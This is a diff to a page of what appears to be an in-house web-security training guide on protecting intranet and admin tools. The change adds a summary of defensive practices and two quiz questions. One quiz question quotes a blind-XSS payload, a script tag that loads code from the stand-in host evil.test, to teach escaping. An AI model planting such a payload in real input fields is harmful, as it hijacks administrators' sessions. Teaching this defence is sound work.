@@ -10,8 +10,8 @@
 <link rel="apple-touch-icon" href="apple-touch-icon.png">
 <link rel="manifest" href="site.webmanifest">
 <meta name="theme-color" content="#f6f5f1">
-<link rel="stylesheet" href="assets/site.css?v=45734ccf2b">
-<script src="assets/consent.js?v=9320b4a322"></script>
+<link rel="stylesheet" href="assets/site.css?v=011d9e8f6d">
+<script src="assets/consent.js?v=62a9ee9371"></script>
 </head>
 <body data-slug="18-intranet-and-admin">
 <div class="win">
@@ -60,6 +60,7 @@
 <p class="prompt">guest@websec ~ % <b>man 18-intranet-and-admin</b></p>
 <h1>18 · Intranet and Admin Security</h1>
 <p class="lede">Admin tools hold the most power, get built fastest, and get reviewed least. Attackers know. Take over one admin and you have every user.</p>
+<div class="tldr">Treat internal admin tools as high-value targets: isolate them on their own subdomain behind VPN + MFA, escape every user-supplied string they display, require step-up re-auth for destructive actions, and audit-log every admin change.</div>
 <h2 class="h-danger">Why admin interfaces are special</h2>
 <p>Admin screens can do everything, and they display stuff the public typed in: tickets, profiles, filenames. Perfect for XSS.</p>
 <p>"Internal" isn't a wall. Staff browsers also read email and browse the web.</p>
@@ -124,13 +125,17 @@ admin.post("/users/:id/role", requireRole("superadmin"), requireRecentAuth(5 * 6
   });
 app.use(vhost("admin.example.com", admin));            <span class="c">// separate host</span></pre>
 </div>
+
+<h2 class="h-try" id="check">Check yourself</h2>
+<div class="quiz" data-a="2"><p>A customer submits <code>&lt;script src="https://evil.test/x.js"&gt;&lt;/script&gt;</code> as their company name. The public app escapes it, so nothing happens there. How can it still compromise you?</p><div class="opts"><button type="button">It runs inside PostgreSQL backups</button><button type="button">It breaks TLS certificates</button><button type="button">An internal admin dashboard renders <code>&lt;%= raw company.name %&gt;</code> and the payload executes inside a logged-in admin's browser (blind XSS)</button><button type="button">It bypasses VPN firewalls directly</button></div><p class="explain">Internal tools view untrusted public data with the highest privileges — escape output and enforce CSP on admin apps just as strictly.</p></div>
+<div class="quiz" data-a="1"><p>Why put the admin app on <code>admin.example.com</code> instead of <code>example.com/admin</code> (assuming cookies omit <code>Domain=</code>)?</p><div class="opts"><button type="button">Subdomains are hidden from DNS scanners</button><button type="button">Same-Origin Policy isolates cookies and DOM access per host, so an XSS bug on <code>example.com</code> can't steal the <code>admin.example.com</code> session</button><button type="button">Rails routes run faster on subdomains</button><button type="button">It removes the need for MFA</button></div><p class="explain">Separate origins + host-only cookies keep a bug on the public site from reaching admin credentials.</p></div>
 </div>
 
 <div class="col"><label class="readmark"><input type="checkbox" id="read-18-intranet-and-admin"> mark section 18 as read</label><div class="pager"><a href="17-dependencies-and-cves.html">◀ 17 Dependencies and CVEs</a><a href="19-misconfiguration-and-errors.html">19 Misconfiguration and Error Handling ▶</a></div></div>
   </main>
   <footer class="site">Based on the <a href="https://guides.rubyonrails.org/security.html">Ruby on Rails Security Guide</a> (CC BY-SA 4.0), the <a href="https://cheatsheetseries.owasp.org/">OWASP Cheat Sheet Series</a>, the <a href="https://owasp.org/Top10/2025/">OWASP Top 10:2025</a> and <a href="https://infosec.mozilla.org/guidelines/web_security.html">Mozilla's Web Security Guidelines</a>. Written for our dev team; code samples are illustrative.</footer>
 </div>
-<script src="assets/site.js?v=534952a2d5"></script>
+<script src="assets/site.js?v=5f3647236f"></script>
 <script src="assets/pages/18-intranet-and-admin.js?v=6ed6f56b7a"></script>
 </body>
 </html>
